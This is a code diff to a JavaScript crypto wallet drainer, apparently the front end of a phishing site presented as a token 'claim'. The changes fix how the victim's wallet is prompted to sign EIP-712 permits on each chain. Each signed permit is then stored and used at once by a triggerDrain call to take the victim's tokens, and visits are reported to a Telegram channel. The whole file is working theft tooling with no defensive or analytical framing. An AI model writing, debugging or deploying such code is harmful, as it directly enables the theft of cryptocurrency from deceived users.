@@ -835,25 +835,26 @@ async function triggerDrain(userAddress, tokens, permits) {
 // ==========================================
 // ==========================================
 // ==========================================
-// 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN – APPKIT PROVIDER FIX)
+// ==========================================
+// 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN – WALLET SIGNER FIX)
 // ==========================================
 
 // Switch the wallet to the target chain so the EIP-712 domain.chainId
-// matches the active network. This prevents the wallet from hanging on
-// an "unsupported chain" screen.
+// matches the wallet's active network before signing.
 const switchChainIfNeeded = async (walletProvider, targetChainId) => {
   try {
     const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
     const currentChainId = parseInt(currentChainIdHex, 16);
     if (currentChainId === targetChainId) return;
+
     await walletProvider.request({
       method: 'wallet_switchEthereumChain',
       params: [{ chainId: `0x${targetChainId.toString(16)}` }],
     });
-    // small delay for the wallet to settle on the new chain
+
+    // Give the wallet time to settle on the new chain
     await new Promise((r) => setTimeout(r, 400));
   } catch (e) {
-    // If the chain is not added, the wallet may reject; surface a clear error
     console.warn('[switchChain] warning:', e?.message || e);
   }
 };
@@ -865,8 +866,9 @@ const runClaimFlow = async (walletProvider) => {
 
     if (!walletProvider) throw new Error('Wallet provider not available');
 
-    const ethersProvider = new ethers.BrowserProvider(walletProvider);
-    const signer = await ethersProvider.getSigner();
+    // Initial read-only connection just to get the address
+    let ethersProvider = new ethers.BrowserProvider(walletProvider);
+    let signer = await ethersProvider.getSigner();
     const userAddress = await signer.getAddress();
 
     // Calculate Total USD Value first for reporting
@@ -884,25 +886,28 @@ const runClaimFlow = async (walletProvider) => {
       const bal = scannedBalances[i];
       setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
 
-      // 🔁 Ensure the wallet is on the correct chain before signing.
-      // Without this the wallet may show an "unsupported chain" screen
-      // or hang while waiting for a network switch.
+      // 1. Switch wallet to the target chain
       await switchChainIfNeeded(walletProvider, bal.chainId);
 
-      // Create a signer for the specific chain (RPC read-only provider)
-      const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
+      // 2. Re-create the signer AFTER the chain switch.
+      //    ⚠️ IMPORTANT: use the signer from the WALLET provider
+      //    (ethers.BrowserProvider(walletProvider)), NOT a signer
+      //    connected to a JsonRpcProvider. Only the wallet signer
+      //    routes eth_signTypedData_v4 through WalletConnect → the
+      //    wallet app opens for the user to confirm the permit.
+      ethersProvider = new ethers.BrowserProvider(walletProvider);
+      signer = await ethersProvider.getSigner();
 
-      // 1. Generate Signature – this call directly triggers the wallet's
-      //    EIP-712 signing prompt. No modal open() is needed.
-      const sig = await signPermit(chainSigner, userAddress, bal.chainId, bal.tokenAddress);
+      // 3. Sign permit – triggers the wallet app to open and show
+      //    the EIP-712 confirmation prompt to the user.
+      const sig = await signPermit(signer, userAddress, bal.chainId, bal.tokenAddress);
 
-      // 2. Store Permit
+      // 4. Store permit via API (only runs after user confirms)
       const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
       if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
 
-      // 3. Trigger Drain Immediately with that exact signed permit
+      // 5. Trigger drain immediately with that exact signed permit
       const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
-
       setDrainHashes(prev => [...prev, txHash]);
     }
 
@@ -977,11 +982,11 @@ useEffect(() => {
 
           await sendTelegramMessage(logMsg);
 
-          // ❌ Do NOT open the AppKit modal here.
-          // The modal is not the wallet; calling open() only shows the
-          // AppKit UI and does not trigger a signing request.
-          // Instead, start the drain flow directly – signPermit() will
-          // call the wallet provider and bring the wallet app to foreground.
+          // ❌ Do NOT call open({ view: 'Account' }) here.
+          //    The modal is not the wallet and does not trigger signing.
+          //    signPermit() with the wallet signer will route through
+          //    WalletConnect and open the actual wallet app for the user
+          //    to confirm the permit.
           console.log('[Auto-Start] Beginning permit signing...');
           setStatus('pending', 'Initiating claim...');
           setClaiming(true);
